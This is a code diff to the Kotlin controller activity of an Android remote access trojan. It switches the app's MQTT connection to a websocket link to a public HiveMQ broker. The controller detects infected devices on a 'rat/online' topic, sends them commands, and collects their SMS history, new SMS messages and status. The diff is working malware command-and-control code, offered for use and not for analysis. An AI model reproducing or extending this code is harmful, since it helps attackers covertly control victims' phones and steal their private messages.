@@ -4,15 +4,16 @@ import android.os.Bundle
 import android.widget.TextView
 import androidx.appcompat.app.AppCompatActivity
 import androidx.cardview.widget.CardView
+import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
-import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
 
 class MainActivity : AppCompatActivity() {
-    private lateinit var mqttClient: MqttClient
+    private lateinit var mqttClient: MqttAndroidClient
     private lateinit var tvLog: TextView
     private lateinit var tvTargetDevice: TextView
     private var targetDevice = ""
-    private val broker = "tcp://broker.hivemq.com:1883"
+    // PAKAI WEBSOCKET
+    private val broker = "ws://broker.hivemq.com:8000/mqtt" 
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -27,11 +28,11 @@ class MainActivity : AppCompatActivity() {
             if (targetDevice.isNotEmpty()) {
                 try {
                     if (mqttClient.isConnected) {
-                        mqttClient.publish("rat/command/$targetDevice", MqttMessage(c.toByteArray()))
+                        mqttClient.publish("rat/command/$targetDevice", MqttMessage(c.toByteArray()), null, null)
                         tvLog.append("\n> Mengirim perintah: $c")
                     } else {
                         tvLog.append("\n> Gagal: Controller Offline")
-                        connect() // Nyoba konek ulang
+                        connect()
                     }
                 } catch (e: Exception) { tvLog.append("\n> Error: ${e.message}") }
             } else { tvLog.append("\n> Target belum terdeteksi") }
@@ -49,35 +50,53 @@ class MainActivity : AppCompatActivity() {
 
     private fun connect() {
         try {
-            mqttClient = MqttClient(broker, "controller_${System.currentTimeMillis()}", MemoryPersistence())
+            mqttClient = MqttAndroidClient(this, broker, "controller_${System.currentTimeMillis()}")
             val options = MqttConnectOptions().apply { 
                 isAutomaticReconnect = true
                 isCleanSession = true
                 connectionTimeout = 10 
             }
-            mqttClient.connect(options)
             
-            runOnUiThread { tvLog.text = "Terkonek ke server. Mencari device..." }
-
-            mqttClient.subscribe("rat/online") { _, msg ->
-                val newDevice = String(msg.payload)
-                if (targetDevice.isEmpty() || targetDevice != newDevice) {
-                    targetDevice = newDevice
+            mqttClient.setCallback(object : MqttCallback {
+                override fun connectionLost(cause: Throwable?) {
+                    runOnUiThread { tvLog.append("\n[-] Koneksi terputus, mencoba ulang...") }
+                }
+                override fun messageArrived(topic: String?, message: MqttMessage?) {
+                    val msg = String(message?.payload ?: return)
                     runOnUiThread {
-                        tvTargetDevice.text = "Target Device: $targetDevice"
-                        tvLog.append("\n[+] Device terdeteksi: $targetDevice")
-                        
-                        try {
-                            mqttClient.subscribe("rat/smshistory/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[SMS] ${String(m.payload)}") } }
-                            mqttClient.subscribe("rat/sms/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[NEW SMS] ${String(m.payload)}") } }
-                            mqttClient.subscribe("rat/status/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[STATUS] ${String(m.payload)}") } }
-                        } catch (e: Exception) {}
+                        if (topic == "rat/online") {
+                            if (targetDevice.isEmpty() || targetDevice != msg) {
+                                targetDevice = msg
+                                tvTargetDevice.text = "Target Device: $targetDevice"
+                                tvLog.append("\n[+] Device terdeteksi: $targetDevice")
+                                try {
+                                    mqttClient.subscribe("rat/smshistory/$targetDevice", 1)
+                                    mqttClient.subscribe("rat/sms/$targetDevice", 1)
+                                    mqttClient.subscribe("rat/status/$targetDevice", 1)
+                                } catch (e: Exception) {}
+                            }
+                        } else {
+                            tvLog.append("\n[LOG] $msg")
+                        }
                     }
                 }
-            }
+                override fun deliveryComplete(token: IMqttDeliveryToken?) {}
+            })
+
+            mqttClient.connect(options, null, object : IMqttActionListener {
+                override fun onSuccess(asyncActionToken: IMqttToken?) {
+                    runOnUiThread { tvLog.text = "Terkonek ke server. Mencari device..." }
+                    try {
+                        mqttClient.subscribe("rat/online", 1)
+                    } catch (e: Exception) {}
+                }
+                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {
+                    runOnUiThread { tvLog.text = "Gagal konek: ${exception?.message}. Coba lagi..." }
+                    android.os.Handler(mainLooper).postDelayed({ connect() }, 5000)
+                }
+            })
         } catch (e: Exception) {
-            runOnUiThread { tvLog.text = "Gagal konek: ${e.message}. Coba lagi 5 detik..." }
-            android.os.Handler(mainLooper).postDelayed({ connect() }, 5000)
+            runOnUiThread { tvLog.text = "Error: ${e.message}" }
         }
     }
 }
